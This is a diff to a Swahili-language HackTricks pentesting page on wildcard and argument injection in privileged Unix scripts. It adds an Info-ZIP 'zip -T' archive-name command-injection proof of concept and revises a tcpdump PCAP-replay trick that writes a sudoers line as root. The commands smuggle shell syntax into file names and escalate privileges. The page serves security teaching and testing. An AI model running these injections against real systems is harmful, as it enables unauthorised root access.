@@ -2,9 +2,11 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> *Glob* (yaani wildcard) **uingizaji wa hoja** hutokea hati yenye ruhusa za juu inapoendesha programu ya Unix kama `tar`, `chown`, `rsync`, `zip`, `7z`, … ikiwa na wildcard isiyonukuliwa kama `*`.  
-> Kwa kuwa ganda hupanua wildcard **kabla** ya kuendesha programu, mshambulizi anayeweza kuunda faili katika saraka ya kazi anaweza kutengeneza majina ya faili yanayoanza na `-` ili yatafsiriwe kama **chaguo badala ya data**, na hivyo kupenyeza bendera zozote au hata amri.<sup>[[6]](#references)</sup>
-> Ukurasa huu unakusanya mbinu muhimu zaidi, utafiti wa hivi karibuni na njia za kisasa za kugundua mashambulizi kwa miaka ya 2023–2025.
+> Uingizaji wa hoja kwa kadi-mwitu (pia huitwa *glob*) **hutokea** wakati hati yenye ruhusa za juu inaendesha programu ya Unix kama vile `tar`, `chown`, `rsync`, `zip`, `7z`, … ikiwa na kadi-mwitu isiyonukuliwa kama `*`.  
+> Kwa kuwa ganda hupanua kadi-mwitu **kabla** ya kuendesha programu, mshambulizi anayeweza kuunda faili kwenye saraka ya kazi anaweza kubuni majina ya faili yanayoanza na `-` ili yafasiriwe kama **chaguo badala ya data**, na hivyo kuingiza kisiri chaguo-bendera zozote au hata amri.<sup>[[6]](#references)</sup>
+> Ukurasa huu unakusanya mbinu muhimu na utafiti wa hivi karibuni hadi mwaka 2026.
+
+Kwa kutafuta kazi zenye ruhusa za juu, tazama [vipima-muda vya cron na systemd](../processes-crontab-systemd-dbus/cron-and-systemd-timers.md). Kwa kuangalia uwezekano mahususi wa rsync kwa daemon, tazama [upimaji wa usalama wa rsync](../../network-services-pentesting/873-pentesting-rsync.md).
 
 ## chown / chmod
 
@@ -107,7 +109,24 @@ Hili bado hufanya kazi licha ya `-- *` kwa sababu CLI ya 7-Zip hukubali waziwazi
 
 ## zip
 
-Kuna mbinu mbili zinazofaa sana wakati programu inapopitisha majina ya faili yanayodhibitiwa na mtumiaji kwa `zip` (iwe kupitia kadi-mwitu au kwa kuorodhesha majina bila `--`).<sup>[[2]](#references)[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="archive-name-injection-in-info-zip-zip--t"></span>Uingizaji wa jina la kumbukumbu katika Info-ZIP `zip -T`
+
+Kuna sehemu nyingine hatarishi wakati kifuniko chenye ruhusa za juu **kinapojaribu kumbukumbu iliyopewa jina na mshambulizi** kwa kutumia `zip -T`, hata kama kifuniko kinapitisha jina hilo kama hoja moja iliyonukuliwa na hakipanui kamwe `*`. Matoleo ya Unix Info-ZIP yaliyoathiriwa huingiza njia ya faili ya kumbukumbu kwenye amri inayotumika kuendesha programu ya kuijaribu. Herufi maalumu za ganda kwenye **jina la faili** la kumbukumbu, si ingizo la kumbukumbu wala chaguo `-TT` lililodungwa, zinaweza kusababisha msimbo kuendeshwa kwa utambulisho wa kifuniko.<sup>[[19]](#references)[[20]](#references)</sup>
+
+Kagua hali ya viraka vya kifurushi kilichosakinishwa: Debian ilisahihisha hili katika `zip` 3.0-16, na viraka vya kurudisha vilivyotolewa na wachuuzi vinaweza kutumia toleo tofauti. Toleo la macOS la `zip` halikuathiriwa katika ripoti ya awali.<sup>[[19]](#references)[[21]](#references)</sup>
+
+Katika saraka ya majaribio inayoweza kutupwa kwenye toleo lililoathiriwa, jaribio hili lisilo hatari huunda kumbukumbu ambayo jina lake halisi lina sintaksia ya ganda, kisha huomba `zip -T` iijaribu. Faili ya alama inaonyesha kuwa amri ya programu ya majaribio ilichanganuliwa na ganda; **hai** hitaji udhibiti wa yaliyomo kwenye kumbukumbu zaidi ya kuunda kumbukumbu halali.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+printf 'test\n' > input.txt
+zip "';id >marker;'.zip" input.txt
+zip -T "';id >marker;'.zip"
+cat marker
+```
+
+### <span class="translation-source-anchor" id="option-looking-member-filenames"></span>Majina ya faili za washiriki yanayofanana na chaguo
+
+Kuna mbinu nyingine mbili za vitendo zinazotumika programu inapopitisha majina ya faili yanayodhibitiwa na mtumiaji kwa `zip` (kupitia kadi-mwitu au kwa kuorodhesha majina bila `--`). Hizi zinahitaji udhibiti wa hoja zinazopitishwa kama *washiriki* , badala ya njia ya kumbukumbu.<sup>[[2]](#references)[[3]](#references)</sup>
 
 - RCE kupitia kiunganishi cha majaribio: `-T` huwasha “jaribu kumbukumbu” na `-TT <cmd>` hubadilisha programu ya majaribio kwa programu yoyote (umbo refu: `--unzip-command <cmd>`). Ikiwa unaweza kuingiza majina ya faili yanayoanza na `-`, gawanya bendera katika majina tofauti ya faili ili uchanganuzi wa chaguo fupi ufanye kazi.<sup>[[2]](#references)[[3]](#references)</sup>
 
@@ -260,10 +279,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- Andika maudhui yoyote kwa kuchezesha tena PCAP iliyotengenezwa kwa makusudi kupitia `-r` (kwa mfano, ili kuongeza mstari wa sudoers).<sup>[[3]](#references)[[18]](#references)</sup>
+- Andika kwa muundo wa PCAP kwa kucheza tena faili ya kunasa iliyotengenezwa kupitia `-r`. Matokeo ya `-w` yanajumuisha vichwa vya binary vya PCAP, kwa hiyo **si** uandishi wa jumla wa baiti kiholela kwa usahihi kamili. Kisomaji maandishi kama sudoers bado kinaweza kukubali mstari wa baadaye wa mzigo hata baada ya kukataa kichwa kuwa sintaksia batili; thibitisha tabia hiyo ya kisomaji kabla ya kutegemea andiko hilo.<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>Unda PCAP yenye payload halisi ya ASCII na uiandike kama root</summary>
+<summary>Cheza tena PCAP yenye mstari wa sudoers uliopachikwa</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -275,6 +294,7 @@ cat sudoers | nc -u 127.0.0.1 9001; kill %1
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -r sudoers.pcap -w /etc/sudoers.d/1111-aaaa \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
+# The output begins with PCAP bytes; validate the target parser before using it.
 ```
 
 </details>
@@ -288,6 +308,8 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 ```
 
 ---
+
+
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
@@ -309,5 +331,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 - [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [Mwongozo wa OpenBSD `scp`](https://man.openbsd.org/scp)
 - [18] [Mwongozo wa tcpdump(8)](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
-
+- [19] [Harry Sintonen - Uingizaji wa amri kupitia chaguo la test la Info-ZIP](https://sintonen.fi/advisories/infozip-test-option-command-injection.txt)
+- [20] [oss-security - Ufichuzi wa uingizaji wa amri kupitia chaguo la test la Info-ZIP](https://www.openwall.com/lists/oss-security/2026/08/14/1)
+- [21] [Debian - Marekebisho ya udungaji wa amri ya Info-ZIP](https://sources.debian.org/data/main/z/zip/3.0-16/debian/patches/fix-command-injection.patch)
 {{#include ../../banners/hacktricks-training.md}}
